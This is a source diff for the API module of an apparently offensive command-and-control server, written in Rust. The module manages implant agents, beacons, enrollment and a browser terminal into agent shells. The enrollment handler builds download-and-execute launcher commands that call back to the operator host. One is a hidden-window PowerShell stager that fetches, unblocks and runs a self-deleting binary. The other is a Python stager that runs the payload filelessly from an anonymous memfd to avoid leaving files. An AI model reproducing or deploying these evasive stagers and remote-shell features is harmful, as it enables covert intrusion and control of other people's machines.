@@ -1,21 +1,21 @@
-
-
-
-
+//! REST API and the small operator web UI.
+//!
+//! Everything is plain JSON over HTTP with a bearer token (`--ui-token`).
+//! The UI is a single static page; no build step, no framework runtime.
 
 use std::sync::Arc;
 
 use axum::extract::ws::{Message, WebSocket, WebSocketUpgrade};
 use axum::extract::{Path, Query, State};
-use futures_util::{SinkExt, StreamExt};
-use tokio::sync::mpsc;
 use axum::http::{header, HeaderMap, StatusCode};
 use axum::response::{IntoResponse, Response};
 use axum::routing::{delete, get, post};
 use axum::{Json, Router};
 use c2_download::DownloadParams;
+use futures_util::{SinkExt, StreamExt};
 use serde::Deserialize;
 use serde_json::{json, Value};
+use tokio::sync::mpsc;
 
 use crate::AppState;
 
@@ -36,7 +36,7 @@ fn not_found(message: &str) -> Response {
     (StatusCode::NOT_FOUND, Json(json!({ "error": message }))).into_response()
 }
 
-
+/// Bearer check against `--ui-token`.
 fn authorized(state: &AppState, headers: &HeaderMap) -> bool {
     let expected = state.ui_token.lock().expect("ui token").clone();
     let Some(expected) = expected else {
@@ -63,6 +63,16 @@ fn guard(state: &AppState, headers: &HeaderMap) -> Option<Response> {
 
 fn agent_value(state: &AppState, agent: &c2_registry::Agent) -> Value {
     let (beacon_mode, beacon_secs) = state.provision.beacon(&agent.id);
+    let settings = state.poll.lock().expect("poll settings").clone();
+    let section = state
+        .registry
+        .schedule(
+            &agent.id,
+            settings.interval_ms(),
+            settings.sections,
+            settings.min_next_ms,
+        )
+        .1;
     json!({
         "id": agent.id,
         "host": agent.host,
@@ -74,6 +84,7 @@ fn agent_value(state: &AppState, agent: &c2_registry::Agent) -> Value {
         "beacon": state.registry.beacon_recent(&agent.id),
         "beaconMode": beacon_mode,
         "beaconSecs": beacon_secs,
+        "section": section,
     })
 }
 
@@ -81,10 +92,14 @@ async fn health(State(state): State<Arc<AppState>>, headers: HeaderMap) -> Respo
     if let Some(response) = guard(&state, &headers) {
         return response;
     }
+    let poll_rps = state.poll_window.lock().expect("poll window").1;
+    let attaches = state.attaches.lock().expect("attaches").len();
     Json(json!({
         "ok": true,
         "agents": state.registry.list_agents().len(),
         "downloads": state.downloads.list().len(),
+        "pollRps": poll_rps,
+        "attaches": attaches,
     }))
     .into_response()
 }
@@ -304,14 +319,11 @@ async fn reconfigure(
     if let Some(response) = guard(&state, &headers) {
         return response;
     }
-    let previous = state
-        .provision
-        .get(&agent_id)
-        .and_then(|row| row.config);
+    let previous = state.provision.get(&agent_id).and_then(|row| row.config);
     match crate::gateway::set_transport(&state.provision, &agent_id, &request.transport) {
         Ok(()) => {
-            
-            
+            // Show the new channel immediately instead of leaving the old
+            // one behind until the agent's next hello arrives.
             if let Some(normalized) = crate::provision::normalize_transport(&request.transport) {
                 state
                     .registry
@@ -474,11 +486,9 @@ async fn create_enrollment(
     if let Some(response) = guard(&state, &headers) {
         return response;
     }
-    let ttl = request.ttl.unwrap_or_else(|| {
-        state
-            .enroll_ttl
-            .load(std::sync::atomic::Ordering::Relaxed)
-    });
+    let ttl = request
+        .ttl
+        .unwrap_or_else(|| state.enroll_ttl.load(std::sync::atomic::Ordering::Relaxed));
     let uses = request.uses.or(Some(1)).filter(|uses| *uses > 0);
     match state
         .sessions
@@ -486,20 +496,19 @@ async fn create_enrollment(
     {
         Ok(token) => {
             tracing::info!(ttl, uses = ?uses, "enrollment token created (api)");
-            let host = state
-                .public_host
-                .lock()
-                .expect("public host")
-                .clone();
+            let host = state.public_host.lock().expect("public host").clone();
             let port = state
                 .gateway_port
                 .load(std::sync::atomic::Ordering::Relaxed);
-            let binary = if cfg!(windows) { "c2-agent.exe" } else { "c2-agent" };
+            let binary = if cfg!(windows) {
+                "c2-agent.exe"
+            } else {
+                "c2-agent"
+            };
             let gateway = format!("{host}:{port}");
             let pubkey = state.noise_keys.public_hex();
-            let command = format!(
-                "{binary} --gateway {gateway} --enroll {token} --server-pubkey {pubkey}"
-            );
+            let command =
+                format!("{binary} --gateway {gateway} --enroll {token} --server-pubkey {pubkey}");
             let http_port = state
                 .gateway_config
                 .lock()
@@ -507,15 +516,15 @@ async fn create_enrollment(
                 .as_ref()
                 .map(|config| config.http_port)
                 .unwrap_or(8080);
-            
-            
+            // The enrollment token doubles as the download credential for
+            // the staged launchers below.
             let stage = format!("http://{host}:{http_port}/stage/{token}");
             let windows = format!(
                 "powershell -nop -w hidden -c \"$env:C2_FILELESS='1';$u='{stage}';$d=Join-Path $env:TEMP ('c'+[guid]::NewGuid().ToString('N')+'.exe');Invoke-WebRequest $u -OutFile $d -UseBasicParsing;Unblock-File -LiteralPath $d;Start-Process -FilePath $d -ArgumentList '--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}','--self-delete' -WorkingDirectory $env:TEMP -WindowStyle Hidden\""
             );
-            
-            
-            
+            // True fileless: the ELF never has a path, it is exec'd from an
+            // anonymous memfd (verified on Linux; /proc/self/fd works where
+            // os.fexecve is missing).
             let linux = format!(
                 "python3 -c \"import os,urllib.request;d=urllib.request.urlopen('{stage}').read();fd=os.memfd_create('c2');os.write(fd,d);os.set_inheritable(fd,True);os.environ['C2_FILELESS']='1';os.execve('/proc/self/fd/%d'%fd,['c2-agent','--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}'],os.environ)\""
             );
@@ -561,7 +570,9 @@ async fn mesh_view(State(state): State<Arc<AppState>>, headers: HeaderMap) -> Re
     }
     let mesh = state.mesh.lock().expect("mesh").clone();
     match mesh {
-        Some(mesh) => Json(crate::mesh::snapshot_value(&mesh, &state.registry, &state)).into_response(),
+        Some(mesh) => {
+            Json(crate::mesh::snapshot_value(&mesh, &state.registry, &state)).into_response()
+        }
         None => Json(json!({
             "node": Value::Null,
             "agents": [],
@@ -728,7 +739,7 @@ async fn set_beacon(
     if let Err(error) = state.provision.set_beacon(&agent_id, mode, interval) {
         return bad_request(&error);
     }
-    
+    // Live update; an offline agent picks it up on its next check-in.
     let frame = json!({ "type": c2_protocol::msg::BEACON, "mode": mode, "intervalSec": interval });
     if state.is_connected(&agent_id) {
         state.send_to_agent(&agent_id, &frame);
@@ -761,7 +772,7 @@ async fn set_tags(
         .collect::<std::collections::BTreeSet<_>>()
         .into_iter()
         .collect();
-    
+    // Operator tags are authoritative and survive reconnects.
     if let Err(error) = state.provision.set_tags(&agent_id, &tags) {
         return bad_request(&error);
     }
@@ -775,8 +786,8 @@ struct PtyQuery {
     token: Option<String>,
 }
 
-
-
+/// Browser terminal for a websocket agent: the same PTY frames the admin
+/// client uses, authenticated with the UI token over this socket.
 async fn pty_ws(
     ws: WebSocketUpgrade,
     State(state): State<Arc<AppState>>,
@@ -800,6 +811,20 @@ async fn pty_ws(
     if state.registry.get_agent(&agent_id).is_none() {
         return not_found("no such agent");
     }
+    // Poll agents get a live socket on demand: the upgrade rides the next
+    // poll reply, so the operator waits at most ~2 intervals. Callers already
+    // on ws are still counted so a shared upgrade outlives the first detach.
+    match crate::attach::begin(&state, &agent_id) {
+        Ok(false) => {
+            let settings = state.poll.lock().expect("poll settings").clone();
+            let timeout = std::time::Duration::from_millis(settings.interval_ms() * 2 + 1_000);
+            if !crate::attach::wait_connected(&state, &agent_id, timeout).await {
+                return bad_request("attach-timeout");
+            }
+        }
+        Ok(true) => {}
+        Err(error) => return bad_request(&error),
+    }
     if !state.transport_supports_pty(&agent_id) {
         return bad_request("this transport has no pty; use the line console");
     }
@@ -816,7 +841,7 @@ async fn bridge_pty(socket: WebSocket, state: Arc<AppState>, agent_id: String) {
     let (events, mut event_rx) = mpsc::unbounded_channel::<Value>();
     state.register_pty_admin(conn_id, tx, events);
     state.set_pty_agent(conn_id, Some(agent_id.clone()));
-    
+    // Warm the shell so the first keystrokes are not lost.
     state.send_to_agent(&agent_id, &json!({ "type": "pty-open" }));
     tracing::info!(agent = %agent_id, "operator opened the web terminal");
     let (mut sink, mut stream) = socket.split();
@@ -877,20 +902,33 @@ async fn bridge_pty(socket: WebSocket, state: Arc<AppState>, agent_id: String) {
     }
     state.unregister_pty_admin(conn_id);
     state.set_pty_agent(conn_id, None);
+    crate::attach::leave(&state, &agent_id);
     let _ = sink.send(Message::Close(None)).await;
     tracing::info!(agent = %agent_id, "operator closed the web terminal");
 }
 
 async fn xterm_js() -> Response {
-    ([(header::CONTENT_TYPE, "text/javascript; charset=utf-8")], XTERM_JS).into_response()
+    (
+        [(header::CONTENT_TYPE, "text/javascript; charset=utf-8")],
+        XTERM_JS,
+    )
+        .into_response()
 }
 
 async fn xterm_css() -> Response {
-    ([(header::CONTENT_TYPE, "text/css; charset=utf-8")], XTERM_CSS).into_response()
+    (
+        [(header::CONTENT_TYPE, "text/css; charset=utf-8")],
+        XTERM_CSS,
+    )
+        .into_response()
 }
 
 async fn xterm_fit() -> Response {
-    ([(header::CONTENT_TYPE, "text/javascript; charset=utf-8")], XTERM_FIT).into_response()
+    (
+        [(header::CONTENT_TYPE, "text/javascript; charset=utf-8")],
+        XTERM_FIT,
+    )
+        .into_response()
 }
 
 async fn ui() -> Response {
